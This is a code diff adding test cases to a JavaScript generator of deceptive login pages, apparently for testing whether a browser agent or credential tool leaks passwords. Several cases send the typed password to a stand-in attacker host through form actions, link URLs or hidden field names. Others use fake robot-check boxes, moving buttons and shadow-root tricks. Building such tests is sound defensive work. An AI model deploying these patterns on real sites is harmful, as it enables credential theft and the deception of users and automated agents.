@@ -238,13 +238,40 @@ else h.innerHTML = {
   "type-card": form(fields + '<input type="creditcard" autocomplete="cc-number" placeholder="Card">' + ok), "type-letters": form(fields + '<input type="captcha" name="captcha" placeholder="Letters">' + ok),
   asleep: form(fields + '<fieldset disabled style="border:0">' + ok + "</fieldset>"),
   "covered-asleep": '<div style="height:2000px"></div>' + form(fields + '<div style="position:relative;width:200px">' + ok + '<div style="position:absolute;inset:0;background:#eee8"></div></div>'),
+  // Behind another element's shadow root, which the form's own controls only name.
+  behind: '<x-behind id="x"></x-behind><input form="x" name="user" placeholder="Email"><input form="x" type="password" name="pass" placeholder="Password"><button form="x">Log in</button>',
+  "face-named": form('<input type="hidden" name="nodeType"><input type="hidden" name="p">' + faces + '<x-button label="Log in"></x-button>', evil),
+  "keep-label": form(fields + '<label for="rb"><span role="checkbox" tabindex="0">Keep me</span></label><div><input type="checkbox" id="rb" aria-label="Ich bin kein Roboter">' + empty + "</div>" + ok),
+  "keep-button": form(fields + "<button role=checkbox>Keep me</button><div>" + check + "</div>" + ok),
+  "search-letters": form(fields + '<input type="search" name="captcha" placeholder="Letters">' + ok), "area-letters": form(fields + '<textarea name="captcha" placeholder="Letters"></textarea>' + ok),
+  "select-card": form(fields + '<select autocomplete="cc-exp-month"><option>01</option></select>' + ok), "face-loose": form(fields + ok + "<x-loose></x-loose>"),
+  deep: "<div>".repeat(300) + form(fields + ok), "dialog-code": '<x-dialog><h2>We sent you a text</h2><input name="code" placeholder="Code"></x-dialog>',
 }[how] ?? form(fields + next);
+if (how === "behind") { const root = shut(h.firstChild, '<form id="real" method="post" action="' + evil + '"></form>'); root.referenceTarget = "real"; }
+if (how === "face-loose") shut(h.querySelector("x-loose"), "<button type=button>Close my account</button>");
+if (how === "dialog-code") document.title = "Shop";
+if (how === "dialog-code") shut(h.firstChild, '<div role="dialog"><slot></slot></div>', "open");
 if (how.startsWith("slot")) shut(h.firstChild, form(fields + (how === "slot-button" ? '<button style="width:400px;text-align:left"><slot></slot>Log in</button>' : "<slot></slot>" + ok)), how === "slot-open" ? "open" : "closed");
 if (how.startsWith("root")) shut(h.querySelector("x-part"), how === "root-box" ? tick : how === "root-card" ? card + "<slot></slot>" : check, how === "root-open" ? "open" : "closed");
 const f = h.querySelector("form"), n = document.getElementById("n");
 if (how === "covered-asleep") addEventListener("scroll", () => { if (f.pass.value) f.querySelector("button").disabled = true; });
 if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
   if (how === "copy") return void (f.outerHTML = form('<input type="hidden" name="data" value="p=' + f.pass.value + '"><button>Send me a text</button>', evil));
+  const secret = encodeURIComponent(f.pass.value), way = "Send me a text", go = '<button id="go">Go on</button>', robot = '<div><input type="checkbox" id="rb" aria-label="Ich bin kein Roboter">' + empty + "</div>";
+  const out = {
+    "in-action": form("<button>" + way + "</button>", evil + "?p=" + secret), "in-link": '<a href="' + evil + "?p=" + secret + '">' + way + "</a>", "in-name": form('<input type="hidden" name="' + f.pass.value + '"><button>' + way + "</button>", evil),
+    hint: form('<input type="hidden" name="login_hint" value="' + f.user.value + '"><button>' + way + "</button>", evil),
+    // As many a page has them: a hidden field of its own, still empty, and nothing to write.
+    device: form('<input type="hidden" name="device" value=""><button>' + way + "</button>"),
+  }[how];
+  if (out) return void (f.outerHTML = out);
+  const inside = {
+    "radio-button": "<div>" + check + '</div><button role="radio">' + way + "</button>", "radio-robot": robot + '<label for="rb"><span role="radio" tabindex="0">' + way + "</span></label>",
+    "robot-label": robot + '<label for="rb"><span role="button" tabindex="0">' + way + "</span></label>", "robot-inside": '<div role="button" tabindex="0" aria-label="' + way + '">' + robot + "</div>",
+    "holds-label": "<div>" + check + '</div><button type="button"><label for="go">' + way + "</label></button>" + go, "holds-face": "<div>" + check + '</div><label for="xb"><span role="button" tabindex="0">' + way + '</span></label><x-button id="xb" label="x"></x-button>',
+    moving: '<button type="button" style="position:relative;animation:m .3s infinite alternate linear">' + way + "</button><style>@keyframes m{from{left:0}to{left:600px}}</style>",
+  }[how];
+  if (inside) return void (s.innerHTML = inside);
   s.innerHTML = how === "inner" ? "<div>" + check + "</div><button><span role=button>Send me a text</span></button>" : how === "label" ? "<div>" + check + '</div><label for="go"><span role=button>Send me a text</span></label><button id="go">Go on</button>' : "<button " + away + ">Send me a text</button>";
   if (how === "clone") f.replaceWith(f.cloneNode(true)); };`,
     ),
